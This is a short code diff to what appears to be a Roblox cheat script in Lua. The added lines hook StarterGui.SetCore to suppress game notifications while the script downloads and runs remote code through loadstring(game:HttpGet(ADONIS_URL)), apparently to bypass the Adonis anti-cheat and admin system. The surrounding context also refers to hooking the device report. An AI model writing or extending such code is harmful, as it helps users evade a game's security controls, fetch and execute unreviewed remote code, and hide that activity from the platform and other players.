@@ -145,11 +145,22 @@ if features.os and isfile(OS_FILE) then
     end
 end
 
+local suppressNotif = false
+do
+    local realSetCore
+    realSetCore = hookfunction(StarterGui.SetCore, function(self, coreName, ...)
+        if suppressNotif and coreName == "SendNotification" then return end
+        return realSetCore(self, coreName, ...)
+    end)
+end
+
 -- Run Adonis bypass (abort if it fails). Runs after the OS hook is installed so the
 -- device report is already protected before this HttpGet yields.
+suppressNotif = true
 local adonisOk, adonisErr = pcall(function()
     loadstring(game:HttpGet(ADONIS_URL))()
 end)
+suppressNotif = false
 if not adonisOk then
     warn("[adoniscries] failed to run:", adonisErr)
     return notify("Error", "Adonis bypass failed to run — aborting")
